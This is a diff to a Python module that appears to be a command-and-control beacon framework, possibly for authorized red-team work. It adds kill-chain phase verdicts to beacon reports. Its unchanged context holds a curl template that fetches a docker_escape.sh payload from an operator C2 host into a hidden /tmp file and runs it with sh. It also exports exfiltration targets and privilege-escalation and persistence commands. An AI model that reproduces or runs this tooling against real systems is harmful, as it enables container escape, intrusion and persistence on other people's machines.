@@ -96,9 +96,7 @@ ESCAPE_RUN_TEMPLATE = "sh {path}"
 ESCAPE_RUN_COMMAND = ESCAPE_RUN_TEMPLATE.format(path=ESCAPE_REMOTE_PATH)
 ESCAPE_VERIFY_TEMPLATE = "sha256sum {path}"
 ESCAPE_PROOF_TOKEN = "lz_escaped"
-ESCAPE_FETCH_TMPL = (
-    "curl -fsS --proto =https --tlsv1.2 https://{lhost}:{c2_port}/s/{script}?sha256={sha} -o {path}"
-)
+ESCAPE_FETCH_TMPL = "curl -fsS --proto =https --tlsv1.2 https://{lhost}:{c2_port}/s/{script}?sha256={sha} -o {path}"
 _ESCAPE_FETCH_RE = re.compile(
     r"^curl -fsS --proto =https --tlsv1\.2 https://[^\s/]+/s/docker_escape\.sh\?sha256=[0-9a-f]{64} "
     r"-o /tmp/\.lz_[0-9a-f]{16}\.sh$"
@@ -278,6 +276,7 @@ class BeaconLoopReport:
         records_seen: Number of beacon records observed.
         verdict: ``success``/``partial``/``aborted``/``timeout``.
         notes: Free-form notes for the operator.
+        phase_verdicts: Evidence-gated verdict summary grouped by kill-chain phase.
     """
 
     client_id: str
@@ -288,6 +287,7 @@ class BeaconLoopReport:
     verdict: str = "aborted"
     notes: list[str] = field(default_factory=list)
     evidence: list[dict[str, Any]] = field(default_factory=list)
+    phase_verdicts: dict[str, dict[str, Any]] = field(default_factory=dict)
 
 
 def _quarantine_corrupt(path: Path) -> Path | None:
@@ -472,6 +472,36 @@ def evidence_verdict(records: list[dict]) -> str:
         if evidence["observed"]:
             return "success"
     return "partial" if saw_output else "aborted"
+
+
+def evidence_phase_verdicts(records: list[dict]) -> dict[str, dict[str, Any]]:
+    """Group observed beacon output by kill-chain phase with evidence verdicts.
+
+    Only records that produced output and carry a mapped kill-chain command
+    prefix enter the summary. A phase is ``success`` when at least one record
+    proves foothold evidence and ``partial`` when output was captured without
+    proof.
+
+    Args:
+        records: Beacon history records (oldest first).
+
+    Returns:
+        Mapping of phase key to ``{verdict, commands, observed}``.
+    """
+    phases: dict[str, dict[str, Any]] = {}
+    for record in records:
+        evidence = record_evidence(record)
+        if evidence["output_chars"] <= 0:
+            continue
+        phase = _killchain_phase_for_command(str(evidence.get("command", "") or ""))
+        if not phase:
+            continue
+        row = phases.setdefault(phase, {"verdict": "partial", "commands": 0, "observed": 0})
+        row["commands"] += 1
+        if evidence["observed"]:
+            row["observed"] += 1
+            row["verdict"] = "success"
+    return phases
 
 
 def plan_ledger_path(client_id: str, sessions_dir: Path = REPORT_DIR) -> Path:
@@ -1627,6 +1657,7 @@ def run_beacon_loop(
     report.commands_queued = queued_all
     if report.verdict == "aborted":
         report.verdict = evidence_verdict(records) if queued_all else "aborted"
+    report.phase_verdicts = evidence_phase_verdicts(records)
     log(f"[beacon_loop] verdict={report.verdict} queued={len(queued_all)}")
     return report
 
@@ -1656,6 +1687,7 @@ def write_report(report: BeaconLoopReport, sessions_dir: Path = REPORT_DIR) -> P
                     "commands_queued": report.commands_queued,
                     "records_seen": report.records_seen,
                     "verdict": report.verdict,
+                    "phase_verdicts": report.phase_verdicts,
                     "notes": report.notes,
                     "evidence": report.evidence[-20:],
                     "finished_at": datetime.now(UTC).isoformat(),
@@ -1678,6 +1710,7 @@ __all__ = [
     "EXFIL_TARGETS_WINDOWS",
     "PRIVESC_COMMAND",
     "PERSIST_COMMAND",
+    "evidence_phase_verdicts",
     "evidence_verdict",
     "record_evidence",
     "filter_authorized",
